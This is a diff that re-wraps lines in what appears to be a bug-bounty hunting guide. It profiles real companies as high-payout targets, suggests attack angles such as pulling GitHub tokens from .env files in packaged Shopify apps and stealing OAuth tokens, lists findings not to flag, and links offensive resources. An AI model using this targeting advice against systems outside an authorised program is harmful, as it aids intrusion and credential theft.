+cookie flags alone, broken external links, pre-account takeover, autocomplete on
+password fields.
 
 ---
 
 ## HIGH-VALUE TARGET PROFILES (From H100 Analysis)
 
-Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target selection and prioritization.
+Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target
+selection and prioritization.
 
 ### Tier 1: Highest ROI Targets
 
@@ -1779,7 +1906,8 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
   - **File uploads** — path traversal, webshell, ExifTool RCE
   - **CI/CD pipelines** — runner token exposure, pipeline job execution
   - **Merge requests** — code review features bypass file restrictions
-- Hunting strategy: Focus on import/export features, check for path traversal in any file copy/move operation
+- Hunting strategy: Focus on import/export features, check for path traversal in
+  any file copy/move operation
 
 **Shopify (8 reports, $50K total bounty)**
 
@@ -1789,7 +1917,8 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
   - **Electron apps** — .env files in packaged apps leak GitHub tokens
   - **Third-party apps** — OAuth misconfigurations in app integrations
   - **Stocky app** — OAuth token theft via redirect_uri manipulation
-- Hunting strategy: Download all Shopify apps, extract .env from asar files, check OAuth flows
+- Hunting strategy: Download all Shopify apps, extract .env from asar files,
+  check OAuth flows
 
 **PayPal (6 reports, $93.9K total bounty — highest $/report)**
 
@@ -1834,7 +1963,8 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 ### Tier 3: Quick Wins
 
 **Snapchat infrastructure** — Jenkins, Grafana, K8s API = instant $10-25K
-**Starbucks** — SQLi on web apps + leaked credentials in repos = consistent findings
+**Starbucks** — SQLi on web apps + leaked credentials in repos = consistent
+findings
 **Razer** — SQLi + command injection on gaming web portals
 **Mail.ru** — SQLi, file upload, memory disclosure
 **LY Corp (LINE)** — HTTP smuggling, OAuth misconfig, privilege escalation
@@ -1870,25 +2000,44 @@ Patterns extracted from 100 highest-upvoted HackerOne reports. Use for target se
 
 ## Safe Patterns (Do Not Flag)
 
-**Smart contracts:** `unchecked` in Solidity 0.8+ with correct reasoning, explicit narrowing casts in 0.8+, MINIMUM_LIQUIDITY burn on first deposit, `SafeERC20`, `nonReentrant` (flag only cross-contract), two-step admin transfer, consistent protocol-favoring rounding without compounding.
+**Smart contracts:** `unchecked` in Solidity 0.8+ with correct reasoning,
+explicit narrowing casts in 0.8+, MINIMUM_LIQUIDITY burn on first deposit,
+`SafeERC20`, `nonReentrant` (flag only cross-contract), two-step admin transfer,
+consistent protocol-favoring rounding without compounding.
 
-**Web/API:** Rate limiting that genuinely prevents exploitation, CSRF tokens that are properly validated, self-XSS without escalation path, logout CSRF without session fixation, non-sensitive information disclosure (stack traces in dev mode only).
+**Web/API:** Rate limiting that genuinely prevents exploitation, CSRF tokens
+that are properly validated, self-XSS without escalation path, logout CSRF
+without session fixation, non-sensitive information disclosure (stack traces in
+dev mode only).
 
-**Infrastructure/Nodes:** Unauthenticated operator RPC (ecosystem standard), plaintext local signer/CL↔EL communication, default bind to 0.0.0.0 (dev convenience), JWT without `exp` when `iat` freshness enforced, version/health endpoints without auth, no CORS headers on non-browser APIs.
+**Infrastructure/Nodes:** Unauthenticated operator RPC (ecosystem standard),
+plaintext local signer/CL↔EL communication, default bind to 0.0.0.0 (dev
+convenience), JWT without `exp` when `iat` freshness enforced, version/health
+endpoints without auth, no CORS headers on non-browser APIs.
 
-**General:** Operator configuration parameters treated as attacker input, "add rate limiting" without amplification attack, "use checked_X instead of saturating_X" when upstream check exists, error messages containing HTTP status codes or generic library errors (not credentials/PII).
+**General:** Operator configuration parameters treated as attacker input, "add
+rate limiting" without amplification attack, "use checked_X instead of
+saturating_X" when upstream check exists, error messages containing HTTP status
+codes or generic library errors (not credentials/PII).
 
 ---
 
 ## RESOURCES
 
 - [HackerOne Hacktivity](https://hackerone.com/hacktivity) — Disclosed reports
-- [HackerOne Top 100 Upvoted](https://reddelexc.github.io/hackerone-reports/#tops_100/TOP100UPVOTED.md) — Highest upvoted reports by bug class and program
-- [HackerOne Top 100 Paid](https://reddelexc.github.io/hackerone-reports/#tops_100/TOP100PAID.md) — Highest paying reports
-- [PortSwigger Web Academy](https://portswigger.net/web-security) — Free vuln labs
+- [HackerOne Top 100
+  Upvoted](https://reddelexc.github.io/hackerone-reports/#tops_100/TOP100UPVOTED.md)
+  — Highest upvoted reports by bug class and program
+- [HackerOne Top 100
+  Paid](https://reddelexc.github.io/hackerone-reports/#tops_100/TOP100PAID.md) —
+  Highest paying reports
+- [PortSwigger Web Academy](https://portswigger.net/web-security) — Free vuln
+  labs
 - [HackTricks](https://book.hacktricks.xyz) — Attack technique reference
-- [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings) — Payload reference
-- [SecLists](https://github.com/danielmiessler/SecLists) — Comprehensive wordlists
+- [PayloadsAllTheThings](https://github.com/swisskyrepo/PayloadsAllTheThings) —
+  Payload reference
+- [SecLists](https://github.com/danielmiessler/SecLists) — Comprehensive
+  wordlists
 - [Solodit](https://solodit.cyfrin.io) — 50K+ searchable audit findings (Web3)
 - [sisakulint](https://sisaku-security.github.io/lint/) — GitHub Actions SAST
 - [interactsh](https://app.interactsh.com) — OOB callback server
